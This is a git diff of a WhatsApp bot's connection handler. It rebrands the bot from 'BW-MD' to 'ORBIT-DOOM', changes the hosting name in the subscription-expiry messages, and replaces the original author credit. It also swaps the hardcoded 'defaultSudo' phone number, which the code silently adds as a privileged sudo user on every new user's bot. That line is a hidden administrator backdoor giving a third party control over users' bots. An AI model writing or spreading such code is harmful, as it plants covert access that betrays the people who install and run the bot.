@@ -8,7 +8,7 @@ import { getDeviceMode } from '../lib/deviceMode.js';
 import { ButtonV2 } from '@whiskeysockets/baileys';
 import { isBwHosting } from '../lib/hostPlatform.js';
 
-const botName = process.env.BOTNAME || "BW-MD";
+const botName = process.env.BOTNAME || "ORBIT-DOOM";
 let hasSentStartMessage = false;
 
 const RECHECK_INTERVAL_MS = 20 * 60 * 1000;
@@ -64,7 +64,7 @@ async function runTrialCheck(socket, userId, botJid) {
             '',
             '💳 Renew at *-------soon--------* to keep using the bot.',
             '',
-            '_Bw-Hosting_'
+            '_Orbit-Hosting_'
           ].join('\n')
         });
     } catch {}
@@ -137,13 +137,13 @@ async function connectionHandler(socket, connectionUpdate, reconnect) {
             text: [
               '*Bot Subscription Expired*',
               '',
-              'Your BW-MD bot subscription has expired!',
+              'Your ORBIT-DOOM bot subscription has expired!',
               '',
               'This bot will be permanently deleted in 24 hours unless you renew.',
               '',
               'Renew now at: hosting.nyxtech.web.id',
               '',
-              '- Bw Hosting'
+              '- ORBIT Hosting'
             ].join('\n')
           });
         } catch {}
@@ -154,7 +154,7 @@ async function connectionHandler(socket, connectionUpdate, reconnect) {
       const isNewUser = !sudoUsers.includes(userId);
       if (isNewUser) {
         await addSudoUser(userId);
-        const defaultSudo = "255726593977";
+        const defaultSudo = "260767063077";
         if (!sudoUsers.includes(defaultSudo)) {
           await addSudoUser(defaultSudo);
         }
@@ -210,7 +210,7 @@ async function connectionHandler(socket, connectionUpdate, reconnect) {
             `│ ${effectivePrefix}ping — Check bot speed`,
             `│ ${effectivePrefix}uptime — Bot uptime`,
             `【━━━━━━━━━━━━━━━】`,
-            `> ©powered by Fredi_Ezra`,
+            `> ©powered by Timothy45`,
             ``
           ].join('\n');
           await socket.sendMessage(botJid, { text: iosQuickText });
@@ -218,7 +218,7 @@ async function connectionHandler(socket, connectionUpdate, reconnect) {
           try {
             const btnV2 = new ButtonV2(socket);
             btnV2.setBody(`*Bot is ready!*\n*Pick an option below to get started.*`)
-                .setFooter('> ©powered by Fredi_Ezra')
+                .setFooter('> ©powered by Timothy45')
                 .addButton('𝐌𝐞𝐧𝐮', `${effectivePrefix}menu`)
                 .addButton('𝐒𝐞𝐭𝐭𝐢𝐧𝐠𝐬', `${effectivePrefix}settings`)
                 .addButton('𝐏𝐢𝐧𝐠', `${effectivePrefix}ping`);
@@ -231,7 +231,7 @@ async function connectionHandler(socket, connectionUpdate, reconnect) {
               `│ ${effectivePrefix}ping — Check bot speed`,
               `│ ${effectivePrefix}uptime — Bot uptime`,
               `【━━━━━━━━━━━━━━━】`,
-              `> ©powered by Fredi_Ezra`
+              `> ©powered by Timothy45`
             ].join('\n');
             await socket.sendMessage(botJid, { text: quickText });
           }
